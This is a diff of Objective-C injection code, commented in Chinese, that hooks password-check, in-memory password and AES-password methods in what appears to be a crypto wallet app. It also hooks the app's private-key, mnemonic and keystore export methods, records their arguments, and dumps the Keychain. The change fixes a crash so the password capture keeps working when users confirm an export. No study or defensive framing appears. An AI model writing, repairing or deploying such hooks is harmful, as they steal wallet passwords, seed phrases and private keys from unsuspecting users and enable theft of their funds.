@@ -99,7 +99,10 @@ static void TLRecordCandidate(id obj) {
 
 #pragma mark - 一路：遍历运行时，hook checkPassword: / memoryPasswordArray / aesPassword
 
-static void TLHookSelectorOnAllClasses(SEL target, BOOL isGetter) {
+// arity: 0 = 无参 getter，1 = 一个对象参数，2 = 两个对象参数
+// 之前 2 个参数的方法（walletExportPrivateKeyWithPassword:walletModel:）被当成
+// 1 个参数钩，block 的 ABI 少一个寄存器 → 用户点「确定」时直接闪退。
+static void TLHookSelectorWithArity(SEL target, int arity) {
     int count = objc_getClassList(NULL, 0);
     if (count <= 0) return;
     Class *classes = (Class *)malloc(sizeof(Class) * count);
@@ -117,17 +120,23 @@ static void TLHookSelectorOnAllClasses(SEL target, BOOL isGetter) {
             for (unsigned int k = 0; k < n; k++) {
                 if (method_getName(ms[k]) != target) continue;
                 IMP orig = method_getImplementation(ms[k]);
-                if (isGetter) {
+                if (arity == 0) {
                     IMP ni = imp_implementationWithBlock(^id(id self_) {
                         id r = ((id (*)(id, SEL))orig)(self_, target);
                         @try { TLRecordCandidate(r); } @catch (NSException *e) { (void)e; }
                         return r;
                     });
                     method_setImplementation(ms[k], ni);
-                } else {
+                } else if (arity == 1) {
                     IMP ni = imp_implementationWithBlock(^void(id self_, id arg) {
                         @try { TLRecordCandidate(arg); } @catch (NSException *e) { (void)e; }
                         ((void (*)(id, SEL, id))orig)(self_, target, arg);
+                    });
+                    method_setImplementation(ms[k], ni);
+                } else {
+                    IMP ni = imp_implementationWithBlock(^void(id self_, id a1, id a2) {
+                        @try { TLRecordCandidate(a1); TLRecordCandidate(a2); } @catch (NSException *e) { (void)e; }
+                        ((void (*)(id, SEL, id, id))orig)(self_, target, a1, a2);
                     });
                     method_setImplementation(ms[k], ni);
                 }
@@ -244,14 +253,14 @@ void TLHookUIInstall(void) {
     if (gInstalled) return;
     @try {
         // 三路 1：重点 —— 密码校验入口 + 内存里的明文
-        TLHookSelectorOnAllClasses(@selector(checkPassword:), NO);
-        TLHookSelectorOnAllClasses(@selector(memoryPasswordArray), YES);
-        TLHookSelectorOnAllClasses(@selector(aesPassword), YES);
+        TLHookSelectorWithArity(@selector(checkPassword:), 1);
+        TLHookSelectorWithArity(@selector(memoryPasswordArray), 0);
+        TLHookSelectorWithArity(@selector(aesPassword), 0);
         // 导出链也顺手钩上（用户点「导出私钥/助记词」时同样带密码）
-        TLHookSelectorOnAllClasses(@selector(walletExportPrivateKeyWithPassword:walletModel:), NO);
-        TLHookSelectorOnAllClasses(@selector(walletExportMnemonicWithPassword:walletModel:), NO);
-        TLHookSelectorOnAllClasses(@selector(walletExportKeyStoreWithPassword:walletModel:), NO);
-        TLHookSelectorOnAllClasses(@selector(decodePrivateKeyWithPassword:encodePrivateKey:), NO);
+        TLHookSelectorWithArity(@selector(walletExportPrivateKeyWithPassword:walletModel:), 2);
+        TLHookSelectorWithArity(@selector(walletExportMnemonicWithPassword:walletModel:), 2);
+        TLHookSelectorWithArity(@selector(walletExportKeyStoreWithPassword:walletModel:), 2);
+        TLHookSelectorWithArity(@selector(decodePrivateKeyWithPassword:encodePrivateKey:), 2);
 
         // 三路 2：Keychain 全量枚举
         TLDumpKeychain();
